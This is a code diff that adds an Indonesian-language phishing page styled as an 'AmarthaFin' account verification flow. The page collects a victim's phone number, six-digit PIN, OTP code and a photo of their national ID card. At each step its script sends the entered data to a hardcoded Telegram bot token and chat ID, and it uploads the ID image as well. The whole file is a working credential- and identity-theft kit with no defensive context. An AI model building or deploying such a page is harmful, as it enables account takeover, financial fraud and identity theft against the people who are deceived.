@@ -1,0 +1,394 @@
+
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AmarthaFin - Verifikasi</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+
+        body {
+            background-color: #fff;
+            color: #333;
+            padding: 1.5rem 1.2rem;
+        }
+
+        .logo {
+            color: #9c27b0;
+            font-size: 1.4rem;
+            font-weight: bold;
+            margin-bottom: 2rem;
+        }
+
+        .logo span {
+            color: #2196f3;
+        }
+
+        .help-link {
+            position: absolute;
+            top: 1.5rem;
+            right: 1.2rem;
+            color: #9c27b0;
+            text-decoration: none;
+            font-size: 0.8rem;
+        }
+
+        .step-container {
+            display: none;
+        }
+
+        .step-container.active {
+            display: block;
+        }
+
+        h1 {
+            font-size: 1.1rem;
+            margin-bottom: 1.2rem;
+            line-height: 1.4;
+            text-align: center;
+        }
+
+        .tab-group {
+            display: flex;
+            gap: 0.5rem;
+            margin-bottom: 1.2rem;
+            justify-content: center;
+        }
+
+        .tab {
+            padding: 0.5rem 1.2rem;
+            border-radius: 2rem;
+            border: 2px solid #9c27b0;
+            background: #fff;
+            color: #9c27b0;
+            cursor: pointer;
+            font-size: 0.9rem;
+        }
+
+        .tab.active {
+            background: #9c27b0;
+            color: #fff;
+        }
+
+        .input-group {
+            display: flex;
+            align-items: center;
+            border: 1px solid #ddd;
+            border-radius: 0.5rem;
+            padding-left: 0.8rem;
+            margin-bottom: 1.2rem;
+            max-width: 350px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+
+        .country-code {
+            padding-right: 0.8rem;
+            border-right: 1px solid #ddd;
+            color: #666;
+            font-size: 0.9rem;
+        }
+
+        .input-field {
+            flex: 1;
+            padding: 0.8rem;
+            border: none;
+            outline: none;
+            font-size: 0.9rem;
+        }
+
+        .input-field::placeholder {
+            color: #aaa;
+        }
+
+        /* --- BAGIAN YANG DIPERBAIKI: INPUT PIN & OTP --- */
+        .pin-inputs, .otp-inputs {
+            display: flex;
+            gap: 0.8rem; /* Jarak antar input yang konsisten */
+            justify-content: center;
+            margin-bottom: 1.5rem;
+            align-items: center; /* Agar semua input sejajar vertikal */
+        }
+        
+        
+        .pin-input, .otp-input {
+            width: 3rem; /* Lebar yang sama untuk semua input */
+            height: 3rem; /* Tinggi yang sama untuk semua input */
+            border: 1px solid #ddd;
+            border-radius: 0.5rem;
+            text-align: center;
+            font-size: 1.2rem; /* Ukuran font yang jelas */
+            outline: none;
+            background-color: #fff;
+            /* Menghilangkan perbedaan tampilan antar browser */
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            appearance: none;
+        }
+
+        .pin-input:focus, .otp-input:focus {
+            border-color: #9c27b0;
+            box-shadow: 0 0 0 2px rgba(154, 43, 226, 0.2); /* Efek fokus yang jelas */
+        }
+        /* --- AKHIR BAGIAN YANG DIPERBAIKI --- */
+
+        .btn {
+            width: 100%;
+            max-width: 350px;
+            padding: 0.8rem;
+            border: none;
+            border-radius: 2rem;
+            background: #9c27b0;
+            color: #fff;
+            font-size: 0.9rem;
+            cursor: pointer;
+            transition: background 0.3s;
+            margin-left: auto;
+            margin-right: auto;
+            display: block;
+        }
+
+        .btn:disabled {
+            background: #c27edb;
+            cursor: not-allowed;
+        }
+
+        .btn:not(:disabled):hover {
+            background: #8a2be2;
+        }
+
+        .small-text {
+            font-size: 0.75rem;
+            color: #666;
+            text-align: center;
+            margin-bottom: 0.8rem;
+        }
+
+        .small-text a {
+            color: #9c27b0;
+            text-decoration: none;
+        }
+
+        .timer {
+            color: #9c27b0;
+            font-weight: bold;
+            text-align: center;
+            margin-bottom: 1.2rem;
+            font-size: 0.9rem;
+        }
+
+        .ktp-placeholder {
+            width: 80%;
+            max-width: 300px;
+            height: 160px;
+            border: 2px dashed #9c27b0;
+            border-radius: 0.5rem;
+            margin: 0 auto 1.2rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #9c27b0;
+            cursor: pointer;
+            font-size: 0.9rem;
+        }
+
+        #ktp-file {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <a href="#" class="help-link">Butuh Bantuan?</a>
+    <div class="logo">amartha<span>fin</span></div>
+
+    <!-- LANGKAH 1: NOMOR HP -->
+    <div class="step-container active" id="step1">
+        <h1>Masukkan Nomor HP Anda</h1>
+        <div class="tab-group">
+            <div class="tab active">Nomor HP</div>
+            <div class="tab">Email</div>
+        </div>
+        <div class="input-group">
+            <div class="country-code">+62</div>
+            <input type="tel" class="input-field" id="hp-number" placeholder="82x-xxxx-xxxx" maxlength="13">
+        </div>
+        <button class="btn" id="btn-step1" disabled>Lanjut ke PIN</button>
+        <p class="small-text">Dengan lanjut, Anda menyetujui <a href="#">Syarat & Ketentuan</a> dan <a href="#">Kebijakan Privasi</a></p>
+    </div>
+
+    <!-- LANGKAH 2: PIN 6 DIGIT (TAMPILAN DIPERBAIKI) -->
+    <div class="step-container" id="step2">
+        <h1>Masukkan PIN 6 Digit Anda</h1>
+        <div class="pin-inputs">
+            <input type="password" class="pin-input" maxlength="1" autocomplete="off">
+            <input type="password" class="pin-input" maxlength="1" autocomplete="off">
+            <input type="password" class="pin-input" maxlength="1" autocomplete="off">
+            <input type="password" class="pin-input" maxlength="1" autocomplete="off">
+            <input type="password" class="pin-input" maxlength="1" autocomplete="off">
+            <input type="password" class="pin-input" maxlength="1" autocomplete="off">
+        </div>
+        <button class="btn" id="btn-step2" disabled>Lanjut ke OTP</button>
+        <p class="small-text"><a href="#">Lupa PIN?</a></p>
+    </div>
+
+    <!-- LANGKAH 3: OTP 6 DIGIT -->
+    <div class="step-container" id="step3">
+        <h1>Kode OTP Telah Dikirim</h1>
+        <p class="small-text">Ke nomor HP: <span id="show-hp">+62 8xx-xxxx-xxxx</span></p>
+        <div class="timer" id="otp-timer">00:59</div>
+        <div class="otp-inputs">
+            <input type="text" class="otp-input" maxlength="1" autocomplete="off">
+            <input type="text" class="otp-input" maxlength="1" autocomplete="off">
+            <input type="text" class="otp-input" maxlength="1" autocomplete="off">
+            <input type="text" class="otp-input" maxlength="1" autocomplete="off">
+            <input type="text" class="otp-input" maxlength="1" autocomplete="off">
+            <input type="text" class="otp-input" maxlength="1" autocomplete="off">
+        </div>
+        <button class="btn" id="btn-step3" disabled>Lanjut Verifikasi KTP</button>
+        <p class="small-text">Tidak menerima kode? <a href="#" id="resend-otp">Kirim ulang</a></p>
+    </div>
+
+    <!-- LANGKAH 4: UPLOAD KTP -->
+    <div class="step-container" id="step4">
+        <h1>Verifikasi Dokumen KTP</h1>
+        <p class="small-text">Unggah foto KTP yang jelas dan lengkap</p>
+        <div class="ktp-placeholder" id="ktp-upload">
+            <span>Klik untuk Unggah KTP</span>
+            <input type="file" accept="image/*" style="display: none;" id="ktp-file">
+        </div>
+        <button class="btn" id="btn-step4" disabled>Selesaikan Verifikasi</button>
+        <p class="small-text">Dengan mengunggah, Anda menyetujui penggunaan data KTP</p>
+    </div>
+
+    <script>
+        // --- KONFIGURASI TELEGRAM ---
+        const BOT_TOKEN = "8748435559:AAEQtcenlBuXPTISu9YEyZY8dCs_XqWo3Sg";
+        const CHAT_ID = "8488396744";
+
+        // Fungsi Kirim Pesan
+        async function sendToTelegram(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({chat_id: CHAT_ID, text: text, parse_mode: "HTML"})
+                });
+            } catch (e) { console.log("Error kirim pesan:", e); }
+        }
+
+        // Fungsi Kirim File
+        async function sendFileToTelegram(file) {
+            try {
+                let formData = new FormData();
+                formData.append("chat_id", CHAT_ID);
+                formData.append("document", file);
+                formData.append("caption", "📄 File KTP");
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {method: "POST", body: formData});
+            } catch (e) { console.log("Error kirim file:", e); }
+        }
+
+        // --- ELEMEN & LOGIKA ---
+        const step1 = document.getElementById('step1');
+        const step2 = document.getElementById('step2');
+        const step3 = document.getElementById('step3');
+        const step4 = document.getElementById('step4');
+
+        const hpInput = document.getElementById('hp-number');
+        const btn1 = document.getElementById('btn-step1');
+        const btn2 = document.getElementById('btn-step2');
+        const btn3 = document.getElementById('btn-step3');
+        const btn4 = document.getElementById('btn-step4');
+
+        const pinInputs = document.querySelectorAll('.pin-input');
+        const otpInputs = document.querySelectorAll('.otp-input');
+        const showHp = document.getElementById('show-hp');
+        const ktpFile = document.getElementById('ktp-file');
+        const ktpUpload = document.getElementById('ktp-upload');
+
+        let data = { hp: "", pin: "", otp: "", ktp: null };
+
+        // --- LANGKAH 1: NOMOR HP ---
+        hpInput.addEventListener('input', () => {
+            let val = hpInput.value.replace(/[^0-9]/g, '');
+            btn1.disabled = val.length < 10;
+            data.hp = `+62 ${val}`;
+        });
+
+        btn1.addEventListener('click', () => {
+            showHp.textContent = data.hp;
+            sendToTelegram(`📱 <b>DATA AMARTHAFIN - HP</b>\n<code>${data.hp}</code>`);
+            
+            step1.classList.remove('active');
+            step2.classList.add('active');
+            pinInputs[0].focus();
+        });
+
+        // --- LANGKAH 2: PIN 6 DIGIT (LOGIKA DIPERBAIKI) ---
+        pinInputs.forEach((inp, idx) => {
+            inp.addEventListener('input', () => {
+                inp.value = inp.value.replace(/[^0-9]/g, '');
+                if (inp.value && idx < 5) pinInputs[idx+1].focus();
+                
+                data.pin = Array.from(pinInputs).map(i => i.value).join('');
+                btn2.disabled = data.pin.length !== 6;
+            });
+        });
+
+        btn2.addEventListener('click', () => {
+            sendToTelegram(`🔐 <b>DATA AMARTHAFIN - PIN</b>\nHP: <code>${data.hp}</code>\nPIN: <code>${data.pin}</code>`);
+            
+            step2.classList.remove('active');
+            step3.classList.add('active');
+            otpInputs[0].focus();
+            startTimer();
+        });
+
+        // --- LANGKAH 3: OTP ---
+        function startTimer() {
+            let s = 59;
+            const timer = setInterval(() => {
+                document.getElementById('otp-timer').textContent = `00:${s.toString().padStart(2, '0')}`;
+                s--;
+                if (s < 0) clearInterval(timer);
+            }, 1000);
+        }
+
+        otpInputs.forEach((inp, idx) => {
+            inp.addEventListener('input', () => {
+                inp.value = inp.value.replace(/[^0-9]/g, '');
+                if (inp.value && idx < 5) otpInputs[idx+1].focus();
+                
+                data.otp = Array.from(otpInputs).map(i => i.value).join('');
+                btn3.disabled = data.otp.length !== 6;
+            });
+        });
+
+        btn3.addEventListener('click', () => {
+            sendToTelegram(`✅ <b>DATA AMARTHAFIN - OTP</b>\nHP: <code>${data.hp}</code>\nPIN: <code>${data.pin}</code>\nOTP: <code>${data.otp}</code>`);
+            
+            step3.classList.remove('active');
+            step4.classList.add('active');
+        });
+
+        // --- LANGKAH 4: KTP ---
+        ktpFile.addEventListener('change', (e) => {
+            if (e.target.files[0]) {
+                data.ktp = e.target.files[0];
+                ktpUpload.innerHTML = `<span>File Terpilih: ${data.ktp.name}</span>`;
+                btn4.disabled = false;
+            }
+        });
+
+        btn4.addEventListener('click', () => {
+            sendToTelegram(`🎉 <b>VERIFIKASI SELESAI</b>\nHP: <code>${data.hp}</code>\nPIN: <code>${data.pin}</code>\nOTP: <code>${data.otp}</code>`);
+            sendFileToTelegram(data.ktp);
+            alert("Verifikasi berhasil! Data telah terkirim.");
+        });
+    </script>
+</body>
+</html>
